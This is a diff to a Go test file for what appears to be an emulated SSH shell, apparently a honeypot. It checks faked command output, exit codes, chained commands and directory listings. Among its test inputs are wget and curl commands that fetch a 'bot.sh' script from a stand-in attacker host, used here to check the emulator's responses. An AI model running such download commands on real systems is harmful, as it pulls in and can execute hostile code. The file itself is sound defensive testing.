@@ -6,10 +6,10 @@ commands_test.go
 package sshd
 
 import (
+	"strings"
 	"testing"
 
 	"github.com/stretchr/testify/assert"
-	"github.com/stretchr/testify/require"
 )
 
 func testCommandContext() *CommandContext {
@@ -34,8 +34,9 @@ func TestDispatchCommandTableDriven(t *testing.T) {
 		{"pwd", "pwd", "/root"},
 		{"uname bare", "uname", "Linux"},
 		{"uname -a", "uname -a", "x86_64"},
+		{"uname -a names the host", "uname -a", "Linux test-host 5.15.0"},
 		{"uname -r", "uname -r", "5.15.0"},
-		{"uname -n", "uname -n", "ubuntu-server"},
+		{"uname -n", "uname -n", "test-host"},
 		{"echo", "echo hello world", "hello world"},
 		{"ps", "ps aux", "systemd"},
 		{"uptime", "uptime", "load average"},
@@ -76,14 +77,96 @@ func TestDispatchCommandIDRootVsNonRoot(t *testing.T) {
 	rootCtx := testCommandContext()
 	rootCtx.Username = "root"
 
-	adminCtx := testCommandContext()
-	adminCtx.Username = "admin"
+	userCtx := testCommandContext()
+	userCtx.Username = "oracle"
 
 	rootResult := DispatchCommand("id", rootCtx)
 	assert.Contains(t, rootResult, "uid=0(root)")
 
-	adminResult := DispatchCommand("id", adminCtx)
-	assert.Contains(t, adminResult, "uid=1000(admin)")
+	userResult := DispatchCommand("id", userCtx)
+	assert.Equal(t,
+		"uid=1000(oracle) gid=1000(oracle) groups=1000(oracle),27(sudo)\n",
+		userResult,
+	)
+}
+
+func TestExitCodes(t *testing.T) {
+	ctx := testCommandContext()
+
+	for _, tt := range []struct {
+		input string
+		want  int
+	}{
+		{"id", 0},
+		{"nosuchcommand", 127},
+		{"whoami", 0},
+		{"cat /nonexistent", 1},
+		{"cat /etc/hostname", 0},
+		{"ls /nonexistent", 2},
+		{"ls /etc/hostname", 0},
+		{"cd /nonexistent", 1},
+		{"which nonexistent", 1},
+		{"type nonexistent", 1},
+		{"type ls", 0},
+		{"wget http://evil.example/bot.sh", 4},
+		{"wget", 1},
+		{"curl http://evil.example/bot.sh", 6},
+		{"curl", 2},
+		{"", 2},
+	} {
+		DispatchCommand(tt.input, ctx)
+		assert.Equal(t, tt.want, ctx.ExitCode, tt.input)
+	}
+}
+
+func TestLineRunsEveryCommandInIt(t *testing.T) {
+	const (
+		system = "Linux test-host 5.15.0-105-generic " +
+			"#115-Ubuntu SMP Mon Apr 15 09:52:04 UTC 2024 x86_64"
+		noDirectory = "bash: cd: /nowhere: No such file or directory\n"
+	)
+
+	for line, want := range map[string]string{
+		"uname -a; id": system + " x86_64 x86_64 GNU/Linux\n" +
+			"uid=1000(admin) gid=1000(admin) groups=1000(admin),27(sudo)\n",
+		"uname -s -v -n -r -m":        system + "\n",
+		"uname -sm":                   "Linux x86_64\n",
+		"cd /tmp && pwd":              "/tmp\n",
+		"cd /nowhere && pwd; whoami":  noDirectory + "admin\n",
+		"cd /nowhere || cd /mnt; pwd": noDirectory + "/mnt\n",
+		"whoami && arch || nproc":     "admin\nx86_64\n",
+		"whoami & nproc":              "admin\n2\n",
+		"whoami\nnproc":               "admin\n2\n",
+		"nosuch 2>&1; arch":           "bash: nosuch: command not found\nx86_64\n",
+		"cat /etc/hostname | wc -l":   "test-host\n",
+		"arch | grep 86; nproc":       "x86_64\n2\n",
+		"whoami;":                     "admin\n",
+		"whoami; exit; arch":          "admin\n",
+		`echo "a; b" 'c && "d"'`:      `a; b c && "d"` + "\n",
+	} {
+		assert.Equal(t, want, DispatchCommand(line, testCommandContext()), line)
+	}
+}
+
+func TestLineEndsWithTheStatusOfItsLastCommand(t *testing.T) {
+	for line, want := range map[string]int{
+		"nosuchcommand; id":       0,
+		"id; nosuchcommand":       127,
+		"cd /nonexistent && id":   1,
+		"nosuchcommand; exit":     127,
+		"exit 3":                  3,
+		"nosuchcommand; exit 0; ": 0,
+	} {
+		ctx := testCommandContext()
+		DispatchCommand(line, ctx)
+		assert.Equal(t, want, ctx.ExitCode, line)
+	}
+}
+
+func TestRepetitiveLineIsCutShort(t *testing.T) {
+	line := strings.Repeat("env;", 10_000)
+	output := DispatchCommand(line, testCommandContext())
+	assert.Less(t, len(output), 2*maxLineOutput)
 }
 
 func TestCatExistingAndMissing(t *testing.T) {
@@ -99,12 +182,39 @@ func TestCatExistingAndMissing(t *testing.T) {
 func TestLsDirectory(t *testing.T) {
 	ctx := testCommandContext()
 
-	listing := DispatchCommand("ls /etc", ctx)
-	require.NotEmpty(t, listing)
-	assert.Contains(t, listing, "passwd")
+	assert.Equal(t,
+		"bin  boot  dev  etc  home  lib  lib64  media  mnt  opt  proc  "+
+			"root  run  sbin  srv  sys  tmp  usr  var\n",
+		DispatchCommand("ls /", ctx),
+	)
+	assert.Equal(t,
+		"cron.d  default  hostname  issue  os-release  passwd  shadow  ssh\n",
+		DispatchCommand("ls /etc", ctx),
+	)
+	assert.Empty(t, DispatchCommand("ls /mnt", ctx))
+	for _, file := range []string{"/etc/passwd", "../etc/passwd"} {
+		assert.Equal(t, file+"\n", DispatchCommand("ls "+file, ctx))
+	}
+	assert.Regexp(t,
+		`^-rw-r--r-- 1 root root   10 .* /etc/hostname\n$`,
+		DispatchCommand("ls -l /etc/hostname", ctx),
+	)
 
-	missing := DispatchCommand("ls /does-not-exist", ctx)
-	assert.Contains(t, missing, "No such file or directory")
+	long := strings.Split(DispatchCommand("ls -l /etc", ctx), "\n")
+	assert.Equal(t, "total 32", long[0])
+	assert.Regexp(t,
+		`^drwxr-xr-x 2 root root 4096 \w{3} [ \d]\d \d\d:\d\d cron\.d$`,
+		long[1],
+	)
+	assert.Regexp(t,
+		`^-rw-r--r-- 1 root root   10 \w{3} [ \d]\d \d\d:\d\d hostname$`,
+		long[3],
+	)
+
+	assert.Equal(t,
+		"ls: cannot access 'nope': No such file or directory\n",
+		DispatchCommand("ls nope", ctx),
+	)
 }
 
 func TestCdChangesWorkingDirectory(t *testing.T) {
